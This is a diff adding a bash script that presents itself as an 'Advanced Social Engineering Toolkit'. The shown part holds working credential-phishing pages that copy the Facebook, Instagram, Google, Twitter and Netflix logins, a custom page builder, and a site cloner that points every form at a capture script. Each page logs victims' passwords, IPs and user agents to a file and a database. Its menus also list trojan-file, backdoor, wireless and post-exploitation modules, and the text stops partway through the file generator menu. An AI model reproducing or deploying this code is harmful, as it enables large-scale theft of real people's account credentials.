@@ -1,0 +1,3059 @@
+#!/bin/bash
+
+# ==================================================
+# Advanced Social Engineering Toolkit (ASET)
+# Version: 4.0 | Codename: Phantom
+# Author: Security Research Team
+# GitHub: https://github.com/your-repo/ASET
+# ==================================================
+
+# Configuration
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[1;33m'
+BLUE='\033[0;34m'
+PURPLE='\033[0;35m'
+CYAN='\033[0;36m'
+WHITE='\033[1;37m'
+NC='\033[0m'
+
+VERSION="4.0"
+CODENAME="Phantom"
+LOCAL_IP=$(hostname -I | awk '{print $1}')
+PUBLIC_IP=$(curl -s ifconfig.me)
+PORT=8080
+LOG_FILE="aset.log"
+RESULTS_DIR="aset_results"
+TEMP_DIR="/tmp/aset"
+CONFIG_FILE="aset.conf"
+
+# Initialize System
+init_system() {
+    echo -e "${YELLOW}[*] Initializing ASET System...${NC}"
+    mkdir -p $RESULTS_DIR
+    mkdir -p $TEMP_DIR
+    mkdir -p templates
+    mkdir -p payloads
+    mkdir -p logs
+    touch $LOG_FILE
+    load_config
+    check_dependencies
+    check_network
+    setup_environment
+}
+
+# Load Configuration
+load_config() {
+    if [ -f $CONFIG_FILE ]; then
+        source $CONFIG_FILE
+    else
+        create_default_config
+    fi
+}
+
+create_default_config() {
+    cat > $CONFIG_FILE << EOF
+# ASET Configuration File
+THREADS=10
+TIMEOUT=30
+LOG_LEVEL="INFO"
+SCAN_DEPTH="NORMAL"
+AUTO_UPDATE=true
+SHODAN_API=""
+CENSYS_API=""
+VIRUSTOTAL_API=""
+NGROK_AUTHTOKEN=""
+EOF
+}
+
+# Banner
+show_banner() {
+    clear
+    echo -e "${CYAN}"
+    cat << "EOF"
+    █████╗ ███████╗███████╗████████╗
+   ██╔══██╗██╔════╝██╔════╝╚══██╔══╝
+   ███████║███████╗█████╗     ██║   
+   ██╔══██║╚════██║██╔══╝     ██║   
+   ██║  ██║███████║███████╗   ██║   
+   ╚═╝  ╚═╝╚══════╝╚══════╝   ╚═╝   
+EOF
+    echo -e "${PURPLE}"
+    echo "         Advanced Social Engineering Toolkit"
+    echo -e "${YELLOW}"
+    echo "               Version: $VERSION - $CODENAME"
+    echo "           Created by Security Research Team"
+    echo -e "${NC}"
+    echo "=================================================="
+    echo -e "${GREEN}[INFO] Local IP: $LOCAL_IP ${NC}"
+    echo -e "${GREEN}[INFO] Public IP: $PUBLIC_IP ${NC}"
+    echo "=================================================="
+}
+
+# Dependency Management
+check_dependencies() {
+    echo -e "${YELLOW}[*] Checking dependencies...${NC}"
+    
+    local deps=("php" "curl" "wget" "python" "git" "ssh")
+    local missing=()
+    
+    for dep in "${deps[@]}"; do
+        if ! command -v $dep &> /dev/null; then
+            missing+=($dep)
+        fi
+    done
+    
+    if [ ${#missing[@]} -gt 0 ]; then
+        echo -e "${YELLOW}[!] Missing dependencies: ${missing[*]}${NC}"
+        install_dependencies
+    else
+        echo -e "${GREEN}[+] All dependencies satisfied${NC}"
+    fi
+}
+
+install_dependencies() {
+    echo -e "${YELLOW}[*] Installing dependencies...${NC}"
+    pkg update && pkg upgrade -y
+    pkg install -y php curl wget python python3 git openssh nmap termux-api
+    pip install requests colorama flask django pyngrok beautifulsoup4
+    install_ngrok
+    install_additional_tools
+}
+
+install_ngrok() {
+    if ! command -v ngrok &> /dev/null; then
+        echo -e "${YELLOW}[*] Installing ngrok...${NC}"
+        wget -q https://bin.equinox.io/c/4VmDzA7iaHb/ngrok-stable-linux-arm.zip
+        unzip -q ngrok-stable-linux-arm.zip
+        mv ngrok /data/data/com.termux/files/usr/bin/
+        chmod +x /data/data/com.termux/files/usr/bin/ngrok
+        rm ngrok-stable-linux-arm.zip
+        echo -e "${GREEN}[+] Ngrok installed successfully${NC}"
+    fi
+}
+
+install_additional_tools() {
+    echo -e "${YELLOW}[*] Installing additional tools...${NC}"
+    
+    # Sublist3r for subdomain enumeration
+    git clone -q https://github.com/aboul3la/Sublist3r.git
+    cd Sublist3r && pip install -q -r requirements.txt && cd ..
+    
+    # Dirsearch for directory bruteforce
+    git clone -q https://github.com/maurosoria/dirsearch.git
+    
+    # CMSmap for CMS detection
+    git clone -q https://github.com/Dionach/CMSmap.git
+    cd CMSmap && pip install -q -r requirements.txt && cd ..
+    
+    echo -e "${GREEN}[+] Additional tools installed${NC}"
+}
+
+# Network Check
+check_network() {
+    echo -e "${YELLOW}[*] Checking network connectivity...${NC}"
+    if ping -c 1 google.com &> /dev/null; then
+        echo -e "${GREEN}[+] Network connectivity confirmed${NC}"
+    else
+        echo -e "${RED}[!] No network connectivity${NC}"
+        exit 1
+    fi
+}
+
+# Environment Setup
+setup_environment() {
+    echo -e "${YELLOW}[*] Setting up environment...${NC}"
+    
+    # Generate wordlists
+    generate_wordlists
+    
+    # Create template directories
+    mkdir -p templates/{facebook,instagram,google,twitter,custom}
+    
+    # Setup results database
+    setup_database
+    
+    echo -e "${GREEN}[+] Environment setup completed${NC}"
+}
+
+generate_wordlists() {
+    echo -e "${YELLOW}[*] Generating wordlists...${NC}"
+    
+    # Common passwords
+    cat > wordlists/passwords.txt << 'EOF'
+admin
+password
+123456
+12345678
+1234
+12345
+qwerty
+password1
+admin123
+letmein
+welcome
+monkey
+123123
+football
+1234567
+1234567890
+abc123
+111111
+1234
+admin@123
+Password
+EOF
+
+    # Common subdomains
+    cat > wordlists/subdomains.txt << 'EOF'
+www
+mail
+ftp
+localhost
+blog
+webmail
+server
+ns1
+ns2
+smtp
+pop
+imap
+admin
+email
+webdisk
+cpanel
+whm
+autodiscover
+autoconfig
+m
+imap
+pop3
+dev
+staging
+test
+api
+EOF
+
+    # Common directories
+    cat > wordlists/directories.txt << 'EOF'
+admin
+administrator
+login
+wp-admin
+wp-login
+phpmyadmin
+mysql
+config
+backup
+uploads
+images
+css
+js
+api
+v1
+v2
+test
+demo
+old
+new
+tmp
+temp
+cgi-bin
+.git
+.svn
+.env
+EOF
+}
+
+setup_database() {
+    local db_file="$RESULTS_DIR/aset.db"
+    
+    sqlite3 $db_file << 'EOF'
+    CREATE TABLE IF NOT EXISTS targets (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        ip TEXT,
+        domain TEXT,
+        service TEXT,
+        port INTEGER,
+        discovered DATETIME DEFAULT CURRENT_TIMESTAMP
+    );
+    
+    CREATE TABLE IF NOT EXISTS credentials (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        username TEXT,
+        password TEXT,
+        source TEXT,
+        captured DATETIME DEFAULT CURRENT_TIMESTAMP
+    );
+    
+    CREATE TABLE IF NOT EXISTS scans (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        target TEXT,
+        scan_type TEXT,
+        results TEXT,
+        started DATETIME DEFAULT CURRENT_TIMESTAMP
+    );
+EOF
+}
+
+# Logging System
+log_event() {
+    local level=$1
+    local message=$2
+    local timestamp=$(date '+%Y-%m-%d %H:%M:%S')
+    
+    echo "[$timestamp] [$level] $message" >> $LOG_FILE
+    
+    case $level in
+        "INFO") echo -e "${GREEN}[INFO] $message${NC}" ;;
+        "WARN") echo -e "${YELLOW}[WARN] $message${NC}" ;;
+        "ERROR") echo -e "${RED}[ERROR] $message${NC}" ;;
+        "SUCCESS") echo -e "${GREEN}[SUCCESS] $message${NC}" ;;
+    esac
+}
+
+# ==================== MAIN MENU SYSTEM ====================
+
+main_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "=================== MAIN MENU ==================="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Phishing Attacks"
+        echo -e "${GREEN}[2]${NC} Malicious File Generator"
+        echo -e "${GREEN}[3]${NC} Link Tracking & Analysis"
+        echo -e "${GREEN}[4]${NC} Social Media Attacks"
+        echo -e "${GREEN}[5]${NC} SMS & Email Spoofing"
+        echo -e "${GREEN}[6]${NC} Wireless Attacks"
+        echo -e "${GREEN}[7]${NC} Information Gathering"
+        echo -e "${GREEN}[8]${NC} Payload Generator"
+        echo -e "${GREEN}[9]${NC} Exploitation Framework"
+        echo -e "${GREEN}[10]${NC} Post-Exploitation"
+        echo -e "${GREEN}[11]${NC} Reporting & Analytics"
+        echo -e "${GREEN}[12]${NC} Settings & Configuration"
+        echo -e "${GREEN}[0]${NC} Exit"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) phishing_menu ;;
+            2) file_generator_menu ;;
+            3) link_tracking_menu ;;
+            4) social_media_menu ;;
+            5) spoofing_menu ;;
+            6) wireless_menu ;;
+            7) info_gathering_menu ;;
+            8) payload_menu ;;
+            9) exploitation_menu ;;
+            10) post_exploitation_menu ;;
+            11) reporting_menu ;;
+            12) settings_menu ;;
+            0) exit_tool ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+# ==================== PHISHING MODULE ====================
+
+phishing_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "================ PHISHING ATTACKS ==============="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Facebook Phishing"
+        echo -e "${GREEN}[2]${NC} Instagram Phishing"
+        echo -e "${GREEN}[3]${NC} Google Phishing"
+        echo -e "${GREEN}[4]${NC} Twitter Phishing"
+        echo -e "${GREEN}[5]${NC} Netflix Phishing"
+        echo -e "${GREEN}[6]${NC} Custom Phishing Page"
+        echo -e "${GREEN}[7]${NC} Clone Website"
+        echo -e "${GREEN}[8]${NC} Start Phishing Server"
+        echo -e "${GREEN}[9]${NC} View Captured Credentials"
+        echo -e "${GREEN}[10]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) create_facebook_phishing ;;
+            2) create_instagram_phishing ;;
+            3) create_google_phishing ;;
+            4) create_twitter_phishing ;;
+            5) create_netflix_phishing ;;
+            6) create_custom_phishing ;;
+            7) clone_website ;;
+            8) start_phishing_server ;;
+            9) view_credentials ;;
+            10) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+create_facebook_phishing() {
+    log_event "INFO" "Creating Facebook phishing page..."
+    
+    local page_dir="$RESULTS_DIR/facebook_phish_$(date +%s)"
+    mkdir -p $page_dir
+    
+    cat > "$page_dir/index.php" << 'EOF'
+<?php
+if($_POST['email'] && $_POST['pass']) {
+    $data = "Facebook Credentials:\n";
+    $data .= "Email: " . $_POST['email'] . "\n";
+    $data .= "Password: " . $_POST['pass'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "User Agent: " . $_SERVER['HTTP_USER_AGENT'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    // Log to database
+    try {
+        $db = new SQLite3('../aset.db');
+        $db->exec("INSERT INTO credentials (username, password, source) VALUES ('" . $_POST['email'] . "', '" . $_POST['pass'] . "', 'Facebook')");
+    } catch(Exception $e) {}
+    
+    header("Location: https://facebook.com");
+    exit();
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Facebook - Log In or Sign Up</title>
+    <style>
+        body { font-family: Helvetica, Arial, sans-serif; background: #f0f2f5; margin: 0; padding: 0; }
+        .container { max-width: 980px; margin: 0 auto; padding: 20px; }
+        .logo { text-align: center; margin: 40px 0; }
+        .login-form { background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); max-width: 400px; margin: 0 auto; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 14px; margin: 8px 0; border: 1px solid #dddfe2; border-radius: 6px; font-size: 17px; }
+        button { width: 100%; background: #1877f2; border: none; border-radius: 6px; color: white; padding: 14px; font-size: 20px; font-weight: bold; cursor: pointer; }
+        .footer { text-align: center; margin-top: 20px; color: #8a8d91; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <h1 style="color: #1877f2; font-size: 48px; margin: 0;">facebook</h1>
+        </div>
+        <div class="login-form">
+            <form method="POST">
+                <input type="text" name="email" placeholder="Email address or phone number" required>
+                <input type="password" name="pass" placeholder="Password" required>
+                <button type="submit">Log In</button>
+            </form>
+            <div class="footer">
+                <a href="#" style="color: #1877f2; text-decoration: none;">Forgotten account?</a> · 
+                <a href="#" style="color: #1877f2; text-decoration: none;">Sign up for Facebook</a>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Facebook phishing page created in: $page_dir"
+    start_local_server "$page_dir" "Facebook Phishing"
+}
+
+create_instagram_phishing() {
+    log_event "INFO" "Creating Instagram phishing page..."
+    
+    local page_dir="$RESULTS_DIR/instagram_phish_$(date +%s)"
+    mkdir -p $page_dir
+    
+    cat > "$page_dir/index.php" << 'EOF'
+<?php
+if($_POST['username'] && $_POST['password']) {
+    $data = "Instagram Credentials:\n";
+    $data .= "Username: " . $_POST['username'] . "\n";
+    $data .= "Password: " . $_POST['password'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "User Agent: " . $_SERVER['HTTP_USER_AGENT'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    try {
+        $db = new SQLite3('../aset.db');
+        $db->exec("INSERT INTO credentials (username, password, source) VALUES ('" . $_POST['username'] . "', '" . $_POST['password'] . "', 'Instagram')");
+    } catch(Exception $e) {}
+    
+    header("Location: https://instagram.com");
+    exit();
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Instagram</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #fafafa; margin: 0; padding: 0; }
+        .container { max-width: 350px; margin: 60px auto; padding: 20px; }
+        .login-box { background: white; border: 1px solid #dbdbdb; padding: 20px 40px; text-align: center; }
+        .logo { font-family: 'Billabong', cursive; font-size: 48px; margin: 20px 0; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 10px; margin: 5px 0; background: #fafafa; border: 1px solid #dbdbdb; border-radius: 3px; font-size: 14px; }
+        button { width: 100%; background: #0095f6; color: white; border: none; padding: 8px; border-radius: 4px; font-weight: bold; margin: 10px 0; }
+        .footer { margin-top: 20px; color: #8e8e8e; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-box">
+            <div class="logo">Instagram</div>
+            <form method="POST">
+                <input type="text" name="username" placeholder="Phone number, username, or email" required>
+                <input type="password" name="password" placeholder="Password" required>
+                <button type="submit">Log In</button>
+            </form>
+            <div class="footer">
+                <a href="#" style="color: #00376b; text-decoration: none; font-size: 12px;">Forgot password?</a>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Instagram phishing page created in: $page_dir"
+    start_local_server "$page_dir" "Instagram Phishing"
+}
+
+create_google_phishing() {
+    log_event "INFO" "Creating Google phishing page..."
+    
+    local page_dir="$RESULTS_DIR/google_phish_$(date +%s)"
+    mkdir -p $page_dir
+    
+    cat > "$page_dir/index.php" << 'EOF'
+<?php
+if($_POST['email'] && $_POST['pass']) {
+    $data = "Google Credentials:\n";
+    $data .= "Email: " . $_POST['email'] . "\n";
+    $data .= "Password: " . $_POST['pass'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "User Agent: " . $_SERVER['HTTP_USER_AGENT'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    try {
+        $db = new SQLite3('../aset.db');
+        $db->exec("INSERT INTO credentials (username, password, source) VALUES ('" . $_POST['email'] . "', '" . $_POST['pass'] . "', 'Google')");
+    } catch(Exception $e) {}
+    
+    header("Location: https://google.com");
+    exit();
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Google</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 0; padding: 0; }
+        .container { max-width: 450px; margin: 100px auto; padding: 20px; }
+        .logo { text-align: center; margin-bottom: 30px; }
+        .login-form { border: 1px solid #dadce0; border-radius: 8px; padding: 40px; }
+        input[type="email"], input[type="password"] { width: 100%; padding: 15px; margin: 10px 0; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; }
+        button { width: 100%; background: #1a73e8; color: white; border: none; padding: 12px; border-radius: 4px; font-size: 16px; cursor: pointer; }
+        .footer { text-align: center; margin-top: 20px; color: #5f6368; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <span style="font-size: 36px; color: #4285f4;">G</span>
+            <span style="font-size: 36px; color: #ea4335;">o</span>
+            <span style="font-size: 36px; color: #fbbc05;">o</span>
+            <span style="font-size: 36px; color: #4285f4;">g</span>
+            <span style="font-size: 36px; color: #34a853;">l</span>
+            <span style="font-size: 36px; color: #ea4335;">e</span>
+        </div>
+        <div class="login-form">
+            <h2 style="text-align: center; color: #202124;">Sign in</h2>
+            <p style="text-align: center; color: #202124;">to continue to Google</p>
+            <form method="POST">
+                <input type="email" name="email" placeholder="Email or phone" required>
+                <input type="password" name="pass" placeholder="Enter your password" required>
+                <button type="submit">Next</button>
+            </form>
+            <div class="footer">
+                <a href="#" style="color: #1a73e8; text-decoration: none;">Forgot email?</a>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Google phishing page created in: $page_dir"
+    start_local_server "$page_dir" "Google Phishing"
+}
+
+create_twitter_phishing() {
+    log_event "INFO" "Creating Twitter phishing page..."
+    
+    local page_dir="$RESULTS_DIR/twitter_phish_$(date +%s)"
+    mkdir -p $page_dir
+    
+    cat > "$page_dir/index.php" << 'EOF'
+<?php
+if($_POST['username'] && $_POST['password']) {
+    $data = "Twitter Credentials:\n";
+    $data .= "Username: " . $_POST['username'] . "\n";
+    $data .= "Password: " . $_POST['password'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "User Agent: " . $_SERVER['HTTP_USER_AGENT'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    try {
+        $db = new SQLite3('../aset.db');
+        $db->exec("INSERT INTO credentials (username, password, source) VALUES ('" . $_POST['username'] . "', '" . $_POST['password'] . "', 'Twitter')");
+    } catch(Exception $e) {}
+    
+    header("Location: https://twitter.com");
+    exit();
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Twitter</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #15202b; margin: 0; padding: 0; color: white; }
+        .container { max-width: 600px; margin: 0 auto; padding: 20px; }
+        .logo { text-align: center; margin: 40px 0; }
+        .login-form { background: #192734; padding: 30px; border-radius: 16px; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 15px; margin: 10px 0; background: #253341; border: 1px solid #38444d; border-radius: 4px; color: white; font-size: 16px; }
+        button { width: 100%; background: #1d9bf0; color: white; border: none; padding: 15px; border-radius: 25px; font-size: 16px; font-weight: bold; cursor: pointer; }
+        .footer { text-align: center; margin-top: 20px; color: #6e767d; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <svg viewBox="0 0 24 24" width="40" height="40" fill="#1d9bf0">
+                <path d="M23.643 4.937c-.835.37-1.732.62-2.675.733.962-.576 1.7-1.49 2.048-2.578-.9.534-1.897.922-2.958 1.13-.85-.904-2.06-1.47-3.4-1.47-2.572 0-4.658 2.086-4.658 4.66 0 .364.042.718.12 1.06-3.873-.195-7.304-2.05-9.602-4.868-.4.69-.63 1.49-.63 2.342 0 1.616.823 3.043 2.072 3.878-.764-.025-1.482-.234-2.11-.583v.06c0 2.257 1.605 4.14 3.737 4.568-.392.106-.803.162-1.227.162-.3 0-.593-.028-.877-.082.593 1.85 2.313 3.198 4.352 3.234-1.595 1.25-3.604 1.995-5.786 1.995-.376 0-.747-.022-1.112-.065 2.062 1.323 4.51 2.093 7.14 2.093 8.57 0 13.255-7.098 13.255-13.254 0-.2-.005-.402-.014-.602.91-.658 1.7-1.477 2.323-2.41z"></path>
+            </svg>
+        </div>
+        <div class="login-form">
+            <h2 style="text-align: center;">Sign in to Twitter</h2>
+            <form method="POST">
+                <input type="text" name="username" placeholder="Phone, email, or username" required>
+                <input type="password" name="password" placeholder="Password" required>
+                <button type="submit">Log In</button>
+            </form>
+            <div class="footer">
+                <a href="#" style="color: #1d9bf0; text-decoration: none;">Forgot password?</a> · 
+                <a href="#" style="color: #1d9bf0; text-decoration: none;">Sign up for Twitter</a>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Twitter phishing page created in: $page_dir"
+    start_local_server "$page_dir" "Twitter Phishing"
+}
+
+create_netflix_phishing() {
+    log_event "INFO" "Creating Netflix phishing page..."
+    
+    local page_dir="$RESULTS_DIR/netflix_phish_$(date +%s)"
+    mkdir -p $page_dir
+    
+    cat > "$page_dir/index.php" << 'EOF'
+<?php
+if($_POST['email'] && $_POST['password']) {
+    $data = "Netflix Credentials:\n";
+    $data .= "Email: " . $_POST['email'] . "\n";
+    $data .= "Password: " . $_POST['password'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "User Agent: " . $_SERVER['HTTP_USER_AGENT'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    try {
+        $db = new SQLite3('../aset.db');
+        $db->exec("INSERT INTO credentials (username, password, source) VALUES ('" . $_POST['email'] . "', '" . $_POST['password'] . "', 'Netflix')");
+    } catch(Exception $e) {}
+    
+    header("Location: https://netflix.com");
+    exit();
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Netflix</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: #000; margin: 0; padding: 0; color: white; }
+        .header { padding: 20px; }
+        .logo { color: #e50914; font-size: 36px; font-weight: bold; }
+        .container { max-width: 450px; margin: 100px auto; padding: 60px; background: rgba(0,0,0,0.75); border-radius: 4px; }
+        h1 { margin-bottom: 28px; }
+        input[type="email"], input[type="password"] { width: 100%; padding: 16px; margin: 10px 0; background: #333; border: none; border-radius: 4px; color: white; font-size: 16px; }
+        button { width: 100%; background: #e50914; color: white; border: none; padding: 16px; border-radius: 4px; font-size: 16px; font-weight: bold; cursor: pointer; margin: 24px 0 12px; }
+        .help { color: #b3b3b3; font-size: 13px; }
+        .footer { margin-top: 60px; color: #737373; }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="logo">NETFLIX</div>
+    </div>
+    <div class="container">
+        <h1>Sign In</h1>
+        <form method="POST">
+            <input type="email" name="email" placeholder="Email or phone number" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit">Sign In</button>
+        </form>
+        <div class="help">
+            <input type="checkbox" id="remember"> <label for="remember">Remember me</label>
+            <a href="#" style="color: #b3b3b3; float: right; text-decoration: none;">Need help?</a>
+        </div>
+        <div class="footer">
+            <p>New to Netflix? <a href="#" style="color: white; text-decoration: none;">Sign up now</a>.</p>
+        </div>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Netflix phishing page created in: $page_dir"
+    start_local_server "$page_dir" "Netflix Phishing"
+}
+
+create_custom_phishing() {
+    log_event "INFO" "Creating custom phishing page..."
+    
+    read -p "Enter page title: " page_title
+    read -p "Enter login field name: " login_field
+    read -p "Enter password field name: " pass_field
+    read -p "Enter redirect URL: " redirect_url
+    
+    local page_dir="$RESULTS_DIR/custom_phish_$(date +%s)"
+    mkdir -p $page_dir
+    
+    cat > "$page_dir/index.php" << EOF
+<?php
+if(\$_POST['$login_field'] && \$_POST['$pass_field']) {
+    \$data = "Custom Phishing - $page_title:\n";
+    \$data .= "$login_field: " . \$_POST['$login_field'] . "\n";
+    \$data .= "$pass_field: " . \$_POST['$pass_field'] . "\n";
+    \$data .= "IP: " . \$_SERVER['REMOTE_ADDR'] . "\n";
+    \$data .= "User Agent: " . \$_SERVER['HTTP_USER_AGENT'] . "\n";
+    \$data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    \$data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', \$data, FILE_APPEND);
+    
+    try {
+        \$db = new SQLite3('../aset.db');
+        \$db->exec("INSERT INTO credentials (username, password, source) VALUES ('" . \$_POST['$login_field'] . "', '" . \$_POST['$pass_field'] . "', 'Custom - $page_title')");
+    } catch(Exception \$e) {}
+    
+    header("Location: $redirect_url");
+    exit();
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>$page_title</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: #f5f5f5; margin: 0; padding: 0; }
+        .container { max-width: 400px; margin: 100px auto; padding: 40px; background: white; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        h2 { text-align: center; margin-bottom: 30px; color: #333; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #ddd; border-radius: 4px; font-size: 16px; }
+        button { width: 100%; background: #007cba; color: white; border: none; padding: 12px; border-radius: 4px; font-size: 16px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>$page_title</h2>
+        <form method="POST">
+            <input type="text" name="$login_field" placeholder="$login_field" required>
+            <input type="password" name="$pass_field" placeholder="$pass_field" required>
+            <button type="submit">Login</button>
+        </form>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Custom phishing page created in: $page_dir"
+    start_local_server "$page_dir" "Custom Phishing - $page_title"
+}
+
+clone_website() {
+    log_event "INFO" "Starting website cloning..."
+    
+    read -p "Enter website URL to clone: " website_url
+    local clone_dir="$RESULTS_DIR/cloned_site_$(date +%s)"
+    mkdir -p $clone_dir
+    
+    echo -e "${YELLOW}[*] Cloning website: $website_url${NC}"
+    
+    # Use wget to clone the website
+    wget --mirror --convert-links --adjust-extension --page-requisites --no-parent --quiet --show-progress -P $clone_dir $website_url
+    
+    if [ $? -eq 0 ]; then
+        log_event "SUCCESS" "Website cloned successfully to: $clone_dir"
+        
+        # Add credential harvesting to forms
+        add_credential_harvesting "$clone_dir"
+        
+        start_local_server "$clone_dir" "Cloned Website"
+    else
+        log_event "ERROR" "Failed to clone website"
+    fi
+}
+
+add_credential_harvesting() {
+    local clone_dir=$1
+    
+    # Find all HTML files and add credential harvesting
+    find $clone_dir -name "*.html" -type f | while read file; do
+        # This is a simplified version - in practice, you'd need to parse and modify forms
+        sed -i 's/<form/<form method="POST" action="capture.php"/g' "$file"
+    done
+    
+    # Create capture.php
+    cat > "$clone_dir/capture.php" << 'EOF'
+<?php
+if($_POST) {
+    $data = "Cloned Site Credentials:\n";
+    $data .= "URL: " . $_SERVER['HTTP_REFERER'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "User Agent: " . $_SERVER['HTTP_USER_AGENT'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "POST Data: " . print_r($_POST, true) . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    // Redirect back to original page
+    header("Location: " . $_SERVER['HTTP_REFERER']);
+    exit();
+}
+?>
+EOF
+}
+
+start_phishing_server() {
+    log_event "INFO" "Starting phishing server..."
+    
+    local phish_dir="$RESULTS_DIR"
+    start_local_server "$phish_dir" "Phishing Server"
+}
+
+view_credentials() {
+    log_event "INFO" "Checking for captured credentials..."
+    
+    echo -e "${CYAN}"
+    echo "================ CAPTURED CREDENTIALS ==============="
+    echo -e "${NC}"
+    
+    # Check text files
+    local found_creds=false
+    
+    for file in $(find $RESULTS_DIR -name "credentials.txt"); do
+        if [ -s "$file" ]; then
+            echo -e "${GREEN}[+] Found credentials in: $file${NC}"
+            cat "$file"
+            echo ""
+            found_creds=true
+        fi
+    done
+    
+    # Check database
+    if [ -f "$RESULTS_DIR/aset.db" ]; then
+        local db_creds=$(sqlite3 "$RESULTS_DIR/aset.db" "SELECT username, password, source, captured FROM credentials ORDER BY captured DESC LIMIT 20")
+        if [ ! -z "$db_creds" ]; then
+            echo -e "${GREEN}[+] Database credentials:${NC}"
+            echo -e "${YELLOW}Username | Password | Source | Time${NC}"
+            echo "$db_creds" | while IFS='|' read -r user pass source time; do
+                echo -e "${WHITE}$user | $pass | $source | $time${NC}"
+            done
+            found_creds=true
+        fi
+    fi
+    
+    if [ "$found_creds" = false ]; then
+        echo -e "${RED}[!] No credentials captured yet${NC}"
+    fi
+    
+    echo -e "${YELLOW}[*] Press Enter to continue...${NC}"
+    read
+}
+
+# ==================== FILE GENERATOR MODULE ====================
+
+file_generator_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "============ MALICIOUS FILE GENERATOR ==========="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Generate Trojan PDF"
+        echo -e "${GREEN}[2]${NC} Generate Malicious APK"
+        echo -e "${GREEN}[3]${NC} Create Backdoor Executable"
